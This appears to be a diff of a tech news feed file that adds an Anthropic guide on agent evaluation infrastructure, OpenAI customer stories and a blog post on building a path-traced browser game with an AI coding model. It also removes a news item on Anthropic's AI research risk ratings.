+A gateway puts one authenticated endpoint in front of all of them. Give the agent one URL and a separate credential for each environment, and let the gateway check identity, authorize each tool, log every call, and pick the route based on that credential. Keep each credential in your company's secrets vault, so the runtime fetches it at start and it is never written into the agent's code or config.
+
+The same gateway can serve every AI tool in the company, such as Claude.ai, so the work benefits far more than this one agent. Having a gateway also gives you a single point that every tool call passes through, so you can record each call and its response there and add them to your logs and transcripts.
+
+Figure 5. The agent makes the same tool call in both environments. The gateway routes calls, but the tools behind it decide how well the agent works. Writing effective tools for agents covers this in detail.
+
+4. An agent runtime
+
+The first version of an agent usually runs on an engineer's laptop. That works for a demo. For the invoice agent, 100 test cases with five trials each is already 500 runs.
+
+Without a shared runtime, a few hundred runs in sequence are too slow, state is hard to maintain between errors, and nobody else can reproduce the result. The score also means less, because the environment you tested is not the one you deploy.
+
+A runtime allows you to pin the harness, package it in a container, and set a network policy with resource limits. In most enterprises, that policy sends the runtime's outbound traffic through the company's egress proxy, which has to allow each host the agent calls. This is where your evaluation and production agent should run. Claude Managed Agents is one option if you don't want to build it yourself.
+
+5. An observability platform
+
+Without an observability platform, you can't explain an eval or production failure, which means you can't fix it either.
+
+Every agent run produces a transcript: each tool call the agent made, what came back, and what it decided next. An observability platform provides a schema for processing agent transcripts across your business. Each transcript can be written to durable and searchable storage, alongside the test case or ID associated with real data and the versions of everything that produced it. When you notice a disagreement in results, you can open the transcript and debug the agent behind it.
+
+It is also where experts review the agent's work. Engineers can't judge whether an exception was resolved correctly, and experts won't read raw JSON.
+
+In many of our FDE engagements, an observability platform has helped us catch problems that would otherwise have been missed, because it lets us drill down into the specific problem the agent is facing as quickly as possible.
+
+On one engagement, the agent was getting cases wrong, and its summaries only said that some of the data wasn't available. The traces showed that the tool fetching that data was failing on every call because an input key needed to be trimmed. We fixed it with one line of code.
+
+Figure 6. A mock of an observability platform. Each run has a score. An expert opens a run, picks a failed test case, reads the transcript and the agent's reasoning down to the step that went wrong, and leaves a verdict and a comment.
+
+Transcripts also make self-improving loops possible, and many of the agents we deploy use one. To accomplish this, a second agent looks for common failure modes across many transcripts and turns the most important ones into evals. It then hillclimbs on those evals by adjusting the first agent or its architecture. Keep some evals out of this loop as a holdout set, so you can tell whether the agent is improving or overfitting. Automating eval design and hillclimbing with Claude shows how to set this up with Claude Code.
+
+Figure 7. A self-improving loop. A second agent reads transcripts from the observability platform, turns common failures into evals, and uses those evals to improve the first agent.
+
+The observability platform also needs approvals of its own. Transcripts contain whatever the agent read, so compliance will want to decide where they are stored, who can open them, and how long they are kept. The review page shows the same records, so it has to be hosted inside your network, with single sign-on and a deployment approval.
+
+6. An evaluation harness
+
+An evaluation harness runs your test cases against the agent and scores the results in a scalable way.
+
+Without it, an eval is an engineer running tasks by hand and pasting answers into a spreadsheet. That fails at scale, and runs stop being comparable because each one was done slightly differently.
+
+The evaluation harness loads each test case and starts a trial on the agent runtime. When the agent finishes, the harness runs the graders and writes the results to the observability platform. During an eval, the agent's changes are saved to a log instead of your real systems, and the graders check that log. You should be able to do all of this with one command.
+
+We recommend building the harness on synthetic data in parallel with work on the rest of the stack. After launch, you can reuse it as a regression test whenever you change the model, the prompt, or a tool.
+
+It's also worth sampling production runs and turning new failures into test cases. This will give you new samples to grow your test set. Equally, the evals need maintenance in order to give a high-quality signal. When the business process changes, we recommend refreshing the frozen copy and the test cases. Experts should also check regularly that the graders still score in the correct way.
+
+What to request in week one
+
+Request
+
+What to ask for
+
+Who usually owns it
+
+What can slow it down
+
+Production data access
+
+Read-only access to workstream input and output data sources
+
+Business unit IT or central platform infrastructure teams
+
+Approvals and sign-offs from requisite teams
+
+Backend access and capacity
+
+API access to each live system the agent will call, its connection and rate limits, and a replica to load test with bursts and retries before the first production run
+
+System owners
+
+Exposing an API, provisioning the replica
+
+Test case schema and data intake
+
+An agreed schema for test inputs and expected answers, and 5 test cases written by experts
+
+Business sponsor, experts, data governance, system owners
+
+Expert availability, data access sign-off
+
+MCP gateway
+
+One endpoint for all systems, with a separate service identity and route for evals and for production
+
+Platform, security
+
+Designing authentication, opening a network path to private systems
+
+Agent runtime
+
+A place to run the agent (usually a sandboxed container), plus the agent harness and the infrastructure that starts and manages runs
+
+Platform, security
+
+Security review of the sandbox and its outbound network access
+
+Observability platform
+
+Approved storage for transcripts, a policy on who can see them and how long they're kept, and a place to host the platform
+
+Compliance, platform
+
+Deciding how sensitive the transcripts are, getting approval to deploy
+
+Evaluation harness
+
+A named engineer with time to build the runner and the first graders
+
+The team building the agent
+
+Lack of dedicated engineering bandwidth
+
+Security and compliance requirements
+
+A written list of the information security, privacy, and audit requirements for the agent and each component, before design starts
+
+Security, compliance, audit
+
+Requirements spread across several teams
+
+A few questions tell you quickly how far from production-ready you are:
+
+Can the agent read realistic data today without touching prod (in an eval environment)? Can it retrieve production data?
+
+If you run the same test case twice, a week apart, will the inputs be identical?
+
+Does switching from eval to production require any change to the agent itself?
+
+Can someone other than the agent's author start a full run of an evaluation?
+
+Is there an approved place to deploy the agent, with its network policy reviewed?
+
+For a failed test case from last week, can you open the transcript and name the agent version that produced it?
+
+Do your experts know how many test cases to write, in what format, and by when?
+
+Do you have the security and compliance requirements in writing?
+
+Do you know how much agent traffic each live system can handle?
+
+It helps to agree on the ownership of these outcomes. We suggest a simple split: the team building the agent owns the evaluation harness and the observability platform. System owners own the MCP servers in front of their systems and the capacity behind them. Security and data governance own access and retention. The business owns the test set and the expert time to review results.
+
+We also recommend asking information security, privacy, and auditing teams for their requirements before you start production-grade building.
+
+When you don't need all of this
+
+It won't always be critical to set up the infrastructure described above. Here are some examples of where you might not ask for everything up front.
+
+You're still deciding whether the use case is worth it. Build the prototype on mock data and show it as quickly as possible. Claude is very good at working backwards from prototypes, so we generally recommend doing this in all instances. Additionally, a live demo that looks real will persuade your teams more than any architecture diagram.
+
+The task is a single model call with no tools. A spreadsheet of inputs and expected outputs and a short script are enough. There is no environment to isolate.
+
+The agent only reads static documents. If the agent is doing something over static data, we recommend using one of our agentic products, like Claude Code.
+
+You're looking for an early win. You can achieve a lot with scheduled tasks in Claude.ai or other simple workflows/agents. You don't need all of this infrastructure if you're looking for quick results and the security and compliance risks are low.
+
+We recommend prioritizing value over building a holistic system that covers all use cases. On one recent engagement, a customer asked us for help with agent platform infrastructure. We agreed with them to pick a few real agent use cases first, and to use those to decide and validate the platform work.
+
+To learn more, we recommend you:
+
+Read Demystifying evals for AI agents for how to design tasks and graders.
+
+Read Automating eval design and hillclimbing with Claude for how to build evals and improve your agent against them.
+
+Read Building agents that reach production systems with MCP for how to connect agents to internal systems.
+
+Read Scaling Managed Agents if you would rather not operate the runtime yourself.
+
+Read How Anthropic's engineers turn ideas into AI agents for how our forward deployed engineers take an agent from idea to production.
+
+Acknowledgements
+
+Written by Alexander Bricken. I'm grateful for contributions from Alex Paris, Mikaela Grace, Tobias Harrison-Noonan, Michael Segner, and Willem Pienaar. This work reflects the collective efforts of our Applied AI and Forward Deployed Engineering teams at Anthropic.
+
+### [Ollive AI keeps agents in check with the Decisions API and Codex](https://openai.com/business/customer-stories/ollive-ai-decisions-api)
+2026-12-14 · OpenAI Blog
+
+> In the healthcare demo, a developer connects Ollive to Codex⁠ and asks why Ollive flagged the phone conversation with the member services agent
+
+In the healthcare demo, a developer connects Ollive to Codex⁠ and asks why Ollive flagged the phone conversation with the member services agent. Codex retrieves Ollive’s finding, identifies the privacy rule at issue, and quotes the fourth turn of the conversation: when the agent read out the member ID.
+
+### [How teams across MIXI build software with Codex](https://openai.com/business/customer-stories/mixi-codex)
+2026-12-14 · OpenAI Blog
+
+> With guidance from Codex, the employee designed the system, wrote the software, bought parts in Tokyo’s Akihabara district, and assembled an infrared receiver
+
+With guidance from Codex, the employee designed the system, wrote the software, bought parts in Tokyo’s Akihabara district, and assembled an infrared receiver. Developing a system that combines hardware and software can take several months. For the Romi trial, the employee built the software prototype in a single day. The system was ready to test in about a week, including the time it took to source the parts. “I’ve rarely worked with hardware myself,” says Murase. “Seeing someone with no development experience find the parts, put it all together, and run a trial with outside partners really impressed me.”
+
+### [At CodeRabbit, a designer turns ideas into software with Codex](https://openai.com/business/customer-stories/coderabbit-design-production-codex)
+2026-12-14 · OpenAI Blog
+
+> With a fine arts background and experience making animations by hand, Isabella knew how much work each frame could require
+
+With a fine arts background and experience making animations by hand, Isabella knew how much work each frame could require. The rabbit had to move, show emotion, eat the carrot, and return in the opposite direction. Simply flipping the image would not work: some text characters needed to change for the return journey.
 
 ### [Accenture to open OT cybersecurity center in Singapore](https://news.google.com/rss/articles/CBMipAFBVV95cUxOTG9XS0M1X2FjcUJOQ3hJNmUwMDRRekVZZEV4a2FNN2htZTFfUHZ1WlAyUDdEZGxnZWNkU3VES3V1X2V5a2o4bVRlcDZ6T090R3ZBVFljcDdZak9zaGV6NllxRjNnT1hFYThhSkZKZVlydzVZUzZ0bmo5TVlsNmFKZVVETmJpRTFibms2WGJBT2ZPaENib3lzb2FQVDVHZ0I5NmJDeQ?oc=5)
 2026-12-13 · Google News: Accenture · Accenture
@@ -429,6 +2098,9 @@ The strongest case for ArtexPot is visibility into the decision-making and tacti
 tony[.]carothers --gmail
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
+### [Accenture plc (ACN) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTFB2NGpONDdnYnFuUlFXaHdtS25FcTN1c3h5bUU3cl83ZzA4UlRFN3oybEVCSmtJRUJBUHRoX0JHX3hVU190RVZyWV9MSEZheFNq?oc=5)
+2026-12-13 · Google News: Accenture · Accenture
 
 ### [Week 50 – 2026](https://thisweekin4n6.com/2026/12/13/week-50-2026/)
 2026-12-13 · This Week in 4n6
@@ -662,62 +2334,222 @@ How rapid AI advances raise questions about liability, vulnerability discovery, 
 
 Whether privacy expectations should change in response to pervasive public cameras, data collection, and digital devices at borders.
 
-### [Accenture plc (ACN) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTFB2NGpONDdnYnFuUlFXaHdtS25FcTN1c3h5bUU3cl83ZzA4UlRFN3oybEVCSmtJRUJBUHRoX0JHX3hVU190RVZyWV9MSEZheFNq?oc=5)
+### [Nvidia Paid PwC $13.4M, Up 34%; Next Test Is Its 10-K](https://news.google.com/rss/articles/CBMiigFBVV95cUxQdXQxaEd4V1JrU0JveElQekxvY0NveGxLdjhRNmN5Z3lqYjZNTU41VXVmdnh3UzczT2h3emtLN2xSOERJSV9nTVFaQ0tEME9pVm1rTDhDUkRsbUg2c1A5OFV4a3ctVDA5M1FRTWNUdHdNZFk0MVZHQklxa1Z5SjBIdWpLenFCcmRkMGc?oc=5)
+2026-12-13 · Google News: PwC · PwC
+
+### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
 2026-12-13 · Google News: Accenture · Accenture
 
-### [Nvidia PwC Audit Fees Up 34% to $13.4M](https://news.google.com/rss/articles/CBMiigFBVV95cUxQdXQxaEd4V1JrU0JveElQekxvY0NveGxLdjhRNmN5Z3lqYjZNTU41VXVmdnh3UzczT2h3emtLN2xSOERJSV9nTVFaQ0tEME9pVm1rTDhDUkRsbUg2c1A5OFV4a3ctVDA5M1FRTWNUdHdNZFk0MVZHQklxa1Z5SjBIdWpLenFCcmRkMGc?oc=5)
-2026-12-13 · Google News: PwC · PwC
+### [Building a photorealistic browser game with GPT-6.3 Astra](https://developers.openai.com/blog/building-afterlight-with-astra)
+2026-12-13 · OpenAI Blog
+
+> I asked it to implement global illumination from first principles, accounting for both the light that falls directly on a surface and the light that bounces onto it from its...
+
+I wanted to see how far I could push GPT-6.3 Astra. Could it build a photorealistic place I could walk around in my browser? I asked it to implement global illumination from first principles, accounting for both the light that falls directly on a surface and the light that bounces onto it from its surroundings.
+
+For me, an abandoned building is a great test. There’s clutter everywhere, half the windowpanes are missing, and late in the afternoon the sun might come through a hole in the wall and hit a pile of rubble. I wanted to turn around and see the graffiti on that same wall lit by sunlight bouncing back off the floor.
+
+Walking around the workshop Astra built for me, I started thinking about water. Imagine standing at the bottom of a drained municipal pool, looking down at the tall windows reflected in puddles at your feet.
+
+Those reflections are the kind of detail I’d always struggled to get right with a model. Even with good textures, you can tell something’s off if wet tile and dry concrete catch the light the same way. What surprised me about GPT-6.3 Astra was how well it could apply what it knows about physics and math to the code in our rendering engine. I could describe what looked wrong, walk back into the room, and see what changed. That made it much faster to try out ideas.
+
+I shared Afterlight with ChatGPT Sites, so you can walk around the pool yourself. I’d wear headphones.
+
+You can already see global illumination at work from the top of the steps. The afternoon sun comes through the broken windows and falls in bright patches across the pool. The wall right under those windows is in deep shade, but some of the light bounces off the floor and back onto it.
+
+Walk down into the basin, face that wall, and press G to switch bounced light off and on. On a touchscreen, use Bounced light in the pause menu. The sunlit patches stay bright. What changes is how well you can see the graffiti and the green of the tiles in the shade.
+
+We used Three.js for the meshes, cameras, and WebGL renderer. Astra wrote the lighting system for Afterlight, including a C++ path tracer to calculate those bounces ahead of time. It also wrote the JavaScript code and GLSL shaders that update the reflections in the puddles as you walk and estimate one bounce of light from your flashlight.
+
+Jump to the prompt I’d start with today.
+
+Sunlight hits the pool floor. Some of it bounces onto the wall and from there back into the room. Global illumination accounts for both direct light and the indirect light that travels from one surface to another.
+
+That’s why a white wall in the shade can pick up a green tint from sunlit tiles nearby. Under the stairs, where less of that light reaches it, the same wall looks darker. Those variations in color and brightness help you see the shape of the room.
+
+With baked lighting, we calculate the light ahead of time and save the result. The sun in Afterlight stays put, so we can trace several bounces once and reuse the result as you walk. Cut a new hole in the roof and we’d have to bake it again.
+
+With real-time lighting, we update the calculation as you play. Swing the flashlight from the tiles to the ceiling and the bounced light changes with it. To keep up, the engine estimates just one bounce for the flashlight.
+
+Getting to the first playable scene
+
+Here’s what I asked Astra to build. I’ve edited the prompts from our conversation for length and clarity.
+
+Build a photorealistic first-person scene in the browser with global illumination and high dynamic range (HDR). I'd like an abandoned building with graffiti and signs that people have been living there. It's golden hour outside. Sunlight comes through broken walls and windows and lights up parts of the interior. It should feel like walking around with a body camera. Start in an empty project and leave the neighboring projects alone. Use reference images, inspect what you render, and split up the work among agents where it helps.
+
+Astra started building the workshop and writing the lighting code. I was curious to see how far it had gotten.
+
+Anything I can try locally?
+
+Steering Astra in Persistent mode
+
+While Astra kept working in Persistent mode, I opened the local URL it gave me and walked around the workshop. The light felt flat, there was hardly any clutter, and the buildings I could see through the windows were pretty basic. I sent Astra that feedback and asked it to make the room bigger and put a drained swimming pool in it.
+
+Persistent mode is the recommended way to run long tasks with GPT-6.3 Astra in Codex. It pushes Astra to work harder and longer, and you can ask questions or steer it as it goes. In this case I changed my mind about the whole building without starting over. I still wanted it to write the global illumination system from scratch.
+
+This is a tech demo for a custom implementation of global illumination. Use whatever other techniques help make the scene more photorealistic.
+
+Turning a reference image into a playable pool
+
+When I described the pool, Astra used ChatGPT Images to make the first image below and went straight to work. That image gave it a reference for where to put the steps and how the afternoon sun should come through the arched windows. I saw it in the transcript, liked it, and let Astra run.
+
+I’m still surprised by how close the two are. Look past the rusty handrail in both images. You can see the arched windows reflected in the little bit of water left at the bottom of the pool.
+
+If you already have a picture of the place you want to build, you can give it to Codex as a reference. To try it with this pool, use the ChatGPT desktop app to take an Appshot with these images in view.
+
+I kept asking Astra to push the level of detail in the models and the quality of the textures and materials. Once I could walk around the pool, I could point out exactly what bothered me. Here are a few of my follow-up prompts, combined.
+
+Put as much detail into modeling the yard I can see through the hole in the wall as you put into the pool. It should be just as cluttered out there. The wall textures are too repetitive. We need a lot more variation. And can we give the tiles a proper glossy finish? I want to see how they reflect the light as I walk past. Can we have 100 times as much clutter and rubble?
+
+You can see why I kept asking about the yard. From this corner of the pool it occupies a tiny part of the picture. Walk up to the hole in the wall and it’s most of the picture.
+
+How long did it take?
+
+I went back through the conversation. Astra sent me a link to the playable workshop 28 minutes after my first prompt in Persistent mode. I asked for the pool, and before the first hour was up, Astra was already testing it at 4K.
+
+From there, a lot of my prompts came from playing. Less than an hour and a half into the project, I was sending Astra a screenshot of some strange squares on a wet floor. I could keep exploring while it worked on a fix, then go back to the same spot and see what had changed.
+
+These days, the longest waits are for my Mac to bake the lighting on the CPU or render frames for a 4K video on the GPU. Once those jobs are running, the calculations themselves don’t use model tokens. One of the later lighting bakes for the original pool took about 41 minutes. I’d had a whole room to walk around in 28.
+
+Building the lighting engine
+
+One of the nice things about setting the whole game at golden hour is that the sun never has to move. A patch of sunlight on the floor illuminates the wall the same way whether I’m standing on the deck or down in the pool. But the reflection of a window in a puddle changes with every step.
+
+Usually I’d pick an engine first and see how close I could get with the lighting tools it gave me. Here I could describe those two effects to Astra, ask it to build the global illumination system, and leave the choice of tools to it.
+
+Astra came up with a hybrid approach. It could calculate the diffuse light bouncing around the building ahead of time, leaving the browser more time each frame for things like the reflection in the puddle.
+
+As with Void Explorer, Astra chose Three.js. It manages the meshes and cameras and draws the scene with WebGL 2. It also lets you supply your own shaders and render a view into a texture. We used that last feature to draw reflections in the water.
+
+Astra wrote the code that models the pool, a C++ path tracer to calculate how light travels through it, and the GLSL shaders that use those calculations to light the scene in the browser. It used Vite to build the app, sharp to prepare the textures, and Playwright to inspect the running game.
+
+Tracing daylight back to the opening
+
+To see how Astra calculated the bounced light, go back to the graffiti on the wall. The path tracer runs on the CPU and uses the building’s geometry and a simplified version of its materials.
+
+The tracer works backward from a point on the graffiti, sending rays out into the room. When one hits the floor, it checks whether sunlight can reach that spot through the hole in the wall. If it can, the angle of the sunlight and the color of the floor both affect how much red, green, and blue light bounces back onto the graffiti.
+
+The tracer also follows paths that bounce off several surfaces. It saves the results in textures called lightmaps that cover the walls, floors, and other surfaces. In the original pool, it averages 768 samples per lightmap pixel, with up to five bounces per path. Computing and storing the light ahead of time is called baking. There’s also a grid of light probes through the rooms for objects that don’t have their own map.
+
+The tracer stores light that comes straight from the sky separately from light that has bounced around the room. That’s what lets us switch the bounced light off and see what it adds.
+
+Look at the depth marker on the right. You can make out the green of the tiles around it and the graffiti below it. The patches of direct sun on the other side of the pool are in exactly the same places.
+
+The browser downloads the baked lighting with the game. It also renders the original hall once from the sun’s point of view to record what blocks the sunlight. As you walk, the shaders consult that shadow map to work out where the sun hits, look up the baked light, and calculate the highlights and reflections for your current view. You can turn around and see the other side of the room without tracing all those bounces again.
+
+The tradeoff showed up when we cut a new doorway in the filtration room. We had to bake the daylight again to account for the opening. Changing the angle of the sun would mean doing that too. If I wanted a day and night cycle or walls you could knock down, I’d put that in the first prompt. It would change how much of the lighting Astra could compute ahead of time.
+
+Making the lighting respond to a moving flashlight
+
+The sun stayed put. The flashlight had to move with me. When I asked Astra for one, I wanted to see the dust in the beam and the light bouncing off whatever I pointed it at.
+
+Astra used a second view, this time from the flashlight, to sample the surfaces in its beam. Each lit patch acts like a small light source. The engine estimates how much light those patches send back into the room, checks for walls in the way, and updates a small grid of light samples near the beam. It’s an approximation of one bounce that runs on the GPU. Aim at a colored wall and even surfaces just outside the beam can pick up some of that color.
+
+In the first test, the air lit up so brightly that it hid the wall. Astra reduced the amount of light scattered by the air until you could see both the dust and the joints between the tiles. You can try it with F .
+
+Prompting Astra for photorealistic materials
+
+What gave away the wall texture was a patch of damaged plaster. I could stand at one end of the pool and see that exact patch repeated all the way down the hall.
+
+I like what Astra did when I asked for more variation. It used the building itself to decide where the wear would show up. Look under the windows and you’ll see streaks where rainwater ran down the wall. There are rust stains below the metal fittings and whole patches of tiles missing along the old waterline.
+
+Then I walked down into the basin.
+
+Can you make the picture crisper? It looks scaled down on my 4K display. I also want the tiles to look more photorealistic, especially the way they reflect light.
+
+The quality setting I was using capped the image at 2.35 million pixels. A 3840 × 2160 frame has about 8.3 million. Astra added a native resolution setting and put the actual pixel dimensions in the menu. I could see at a glance what resolution I was actually playing at.
+
+The funny thing about asking for glossy tiles is that Astra specifically asked for no shine when it generated the texture. Here’s part of its image generation prompt for the ivory ceramic.
+
+Just ONE continuous surface, absolutely NO tile divisions, no joints, grout, edges […] Flat uniform diffuse light, no shine or shadows.
+
+The image gave us the color of the glaze, down to the hairline cracks and yellow water stains. Astra wrote a shader to lay out the tiles, recess the grout, and vary the roughness of the surface. That way the engine could work out where the shine belonged as I moved.
+
+Try walking sideways while looking down. On intact glaze, the reflection of a window moves with you. It breaks up at the chipped edges and grout, then becomes much sharper where water has collected. A highlight painted into the texture would stay in the same place.
+
+Look straight down at a glazed tile and you can see its color through the glaze. Look along the floor toward the windows and their reflection can almost hide the color. The shallower the angle, the more light the glaze reflects. That’s the Fresnel effect.
+
+Roughness changes how sharp that reflection is. On a smooth tile you might make out the bars of a window. A scuffed patch scatters the reflected light in more directions, blurring the bars. At a chipped edge, the surface tilts, so it reflects a different part of the room.
+
+This is an example of physically based rendering. Astra’s shader uses the color, roughness, and orientation of the surface at each point to work out how it reflects light. You can change the finish of a tile without changing the image that gives it its color.
+
+Here too, Astra combined two techniques. For the tiles on the walls, it stored views of the room at several points. The shader uses these reflection probes to approximate what you’d see in the glaze from different angles. For a puddle on the floor, the engine draws a planar reflection by rendering a fresh view from a mirrored camera as you move.
+
+As for my request for a hundred times more rubble, Astra built a generator for 2.4 million small fragments around the larger piles. The renderer skips pieces hidden in other rooms or too small to see from where you’re standing. Only the larger fragments contribute individually to the shadows and the lighting bake. That lets me see individual tile chips underfoot without drawing them from the other end of the hall.
+
+Sending a screenshot and describing how I moved
+
+I sent Astra a screenshot of some strange squares in the light on a wet floor. It found the radiator in the picture and reproduced the view.
+
+The top of the concrete foundation was at exactly the same height as the finished floor. The renderer couldn’t consistently decide which surface was in front, a problem called z-fighting. Astra lowered the foundation and checked the reflection again from three positions. I’d described it as a lighting problem.
+
+Another screenshot came with a single observation.
+
+The light blinks in this corridor as I walk in and out.
+
+You couldn’t see the blink in the screenshot. The picture told Astra which doorway I meant, and in and out told it how to reproduce it. The exposure was steady. The engine was changing which parts of the neighboring room and which shafts of light it drew as I crossed the threshold.
+
+Astra wrote a browser test that puts the camera on either side of the threshold, ten micrometers apart, and compares the frames with motion and grain turned off. The views should be almost identical. The test repeats the comparison facing the other way.
+
+One of the fixes was to change what the engine considers visible through a door. To draw the reflection on a wet floor, it looks at the scene from a virtual camera below the floor. From there, part of the view into the next room passes below the threshold. Astra extended the opening downward for that visibility check. It also changed how the engine calculates the distance a ray travels through the haze in each room.
+
+We kept that test. It caught the same kind of flicker in rooms we built later. If you send Astra a screenshot of a problem like this, I’d include where you were walking and which way you were looking. Then ask it to save the view and repeat the same movement after the fix.
+
+Designing a second pool that still feels open
+
+I’d spent so much time asking Astra to chip the tiles and cover the floor in rubble that I started wondering how the same lighting would look in a pool that was still open. I wanted the showers running and toys drifting in the water, as if everyone had disappeared a few seconds ago.
+
+Walk me through the transition and what I'd see and hear room by room. I want it pristine, full of pool toys, and increasingly eerie. Don't implement it yet. Rework the sound in both areas. No music, and nothing physically hunting the player. I want to hear the pool, the machinery, and once in a while a strange cracking sound.
+
+Astra wrote out the walk, room by room. It suggested a passage behind the old filtration tanks. The farther you went, the cleaner the building would get. You’d hear water running through the pipes long before you saw the pool.
+
+I liked that idea. When I asked Astra to go ahead and build it, I added, “I want the water, the pool toys and the lighting to be insanely photorealistic.” Astra divided the work on the rooms, water, toys, lighting, and sound among subagents.
+
+In the game, you can follow the sign for Bassin n° 2 behind the tanks. You hear running water as the plaster gives way to clean tiles. You walk through the changing room, past a running shower, and through a shallow footbath. On the other side of the doors, the pool is full of water and inflatable toys. There’s nobody there.
+
+The toys gave us another reason to combine baked and dynamic lighting. As a float drifts across the pool, its shadow has to move with it. Astra added a separate shadow map for moving objects and kept the baked light for the room.
+
+Walking between the two wings turned up a problem with the flashlight. Its bounced light passed straight through partitions in the new wing because the code still only checked for walls in the old one. Astra extended that check to both wings.
+
+On a recording of that same walk, my footsteps were loud enough to drown out the machinery in places. Astra listened to it and adjusted the mix.
+
+You can feel those footsteps too. Each time your foot lands, the camera gives a little jolt. The game times both the sound and the jolt by measuring how far you actually moved after checking for collisions. Walk into a wall and hold the forward key, and you stop taking steps. After a run, the rise and fall of the camera slows as you catch your breath.
+
+The game synthesizes the sound in the browser with the Web Audio API. You hear machinery through the opening that leads to it, and the echo changes as you move between rooms. An occasional crack or a splash behind you gives you a reason to stop and look back. There’s still nothing chasing you.
+
+Using one drawing for the skylight and the light it casts
+
+In the first pool, I’d been watching the sun come through broken windows. While Astra was working on the second, I wondered what that same light would look like coming through stained glass.
+
+I'd love a pool with a mosaic skylight that casts colored light throughout the room, with sculptures, stone columns, and marble.
+
+Astra drew the skylight in code, with eight irises around a central flower and a dragonfly in each corner. The same image gives the glass its color, filters the light in the bake, and projects the pattern onto the marble in the running game. The sunbeam is deliberately redirected in this room to put the pattern where we wanted it.
+
+This is what I like about having access to the engine. We could work on the drawing, the geometry of the frame holding the glass, and the way light passes through it in the same conversation. You can start in the marble bath and look from the glass to the columns and down into the water.
+
+If you play on a compatible display and browser, Afterlight can use WebGPU to display the highlights in HDR. The images here are in standard dynamic range.
+
+Sunlight glinting off the water can be many times brighter than a white tile beside it. Afterlight keeps that range of brightness in its calculations even if you’re playing on a standard display.
+
+The engine then maps those values to the range your screen can show. That’s called tone mapping. On a standard display, it squeezes the brightest values closer together. With HDR output, the glint can get much brighter while the white tile stays about the same.
+
+You can see the camera adjust its exposure on either display. Face the bright windows and the image darkens quickly. Turn back into the room and it brightens more slowly. That’s why we held exposure fixed in the two screenshots of bounced light. Otherwise the camera could brighten the darker view and hide some of the difference.
+
+What you can try today
+
+If you want to try building your own 3D engine, here’s a prompt you can adapt. I shared a version of it after building Afterlight.
+
+Build me the most photorealistic first-person experience you can get running in a browser. I want to see how far we can push a custom game engine with HDR and a global illumination system built from first principles. I’m imagining an abandoned municipal swimming pool. It’s been empty for years. Broken tiles, graffiti, a little water left in the deep end, traces of people who’ve been living there. It’s filthy. But outside it’s a beautiful sunny day, late in the afternoon. Low sunlight comes through the broken windows and holes in the roof. I want to see it hit the wet tiles and light up a wall the sun never touches. I want to feel like I’m walking through this place with a body camera. Let me walk right up to things, look down at my feet, and turn around. The view back into the room should be just as convincing as the opening shot. Study real photos for scale, materials, and light. Build the scene in code. Work out what you can bake ahead of time and what needs to react as I move.
+
+Pick a place you’d like to explore and tell Astra what you want to be able to do there. Ask for a version you can play early. Walking around that first room gave me more ideas than I could have put in the prompt.
+
+I’d still like to walk into that pool at sunrise and watch the light move across the tiles over the course of the day. And every time I look through the hole in the wall, I want to keep walking. Could I get GPT-6.3 Astra to build a whole neighborhood with as much detail as we put into that one room? Maybe I’ll try that next.
 
 ### [AI in the TMT sector: from experimentation to the question of returns](https://news.google.com/rss/articles/CBMihAFBVV95cUxOTm5wRzFWNEFFZ2Jqblo2d2swQzB4SHJkbmVsa1ZySGNoaXR0SmRXQzI1aGRZdTFtMTdENlUzWUtJWGVjWWZiWTNoS1pZN3hkWTQxaHhGRkJOYkZ6RUhGNjFXa09FcWNscFNzdG5ZSXhGMjhva3RkMXZOR1dVMHl0REVyZWI?oc=5)
 2026-12-12 · Google News: KPMG · KPMG
 
 ### [How Chinese Developers Can Legally Resolve International AI Service Payment Barriers](https://news.google.com/rss/articles/CBMiV0FVX3lxTE53WjdFNjdoa1lWVl80ME1jQWYzcnl6bUtTWDBpYWpZUXBnVTFFRWR1bFB3eGFVRkQzQkVZN0xqYkdwVlhvazNCblNRLTBhRFUxNUZBd1J4RQ?oc=5)
 2026-12-12 · Google News: Alert Logic
-
-### [Anthropic warns that AI research automation risks are becoming harder to assess](https://securityaffairs.com/205366/ai/anthropic-warns-that-ai-research-automation-risks-are-becoming-harder-to-assess.html)
-2026-12-12 · Security Affairs · Anthropic
-
-> Last month, Amodei announced that Anthropic had postponed the start of training its next advanced model until January to allow more time to strengthen security
-
-Anthropic raises its AI research automation risk rating, warning that faster advances make powerful systems harder to assess and control.
-
-Anthropic raised its assessment of catastrophic risks from automated AI research on Thursday. Its CEO also criticized tech leaders, including Mark Zuckerberg and Jensen Huang, for failing to grasp how complex and unpredictable AI systems are. Reuters reports that both moves reflect growing worry about the pace of AI advances, and about whether developers can assess and contain the risks as powerful systems begin to help build themselves.
-
-The company now rates the risk of using AI models to train their successors as “uncertain.” In August it called that risk “low.” It points to advances in its latest models and to security concerns.
-
-“We can no longer confidently say that the risk is low, although we think ⁠calling it ‘medium’ or ‘high’ would be an overstatement,” Anthropic said in a statement shared by Reuters.
-
-Corporate statements rarely hedge in both directions at once, so it’s worth reading twice.
-
-AI could accelerate its own development, making future systems more powerful at an increasingly rapid pace and harder to assess or control. Anthropic has also raised its assessment of the danger that AI systems could cause serious harm by acting against human intentions. It still considers this risk low, but says it has increased since August.
-
-The company is taking precautions as its models become more capable. Last month, Amodei announced that Anthropic had postponed the start of training its next advanced model until January to allow more time to strengthen security. Research is not yet fully automated, the company says. But its models have already produced improvements independently that were good enough to be deployed in production systems.
-
-Anthropic warns that allowing these capabilities to advance without careful oversight could make AI development accelerate even faster and create new risks. Its latest internal model, called “Model 7”, is significantly more capable than the models assessed in August. This makes it harder to predict what the technology might do and how to contain it. The company also acknowledges that its assessment of the risks posed by AI systems that may act against human intentions is partly based on subjective judgments.
-
-“Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could ​increase a broad range of risks,” Anthropic added.
-
-This week, Anthropic announced it would ban customers from using its models to develop code-breaking techniques that target current and future encryption systems.
-
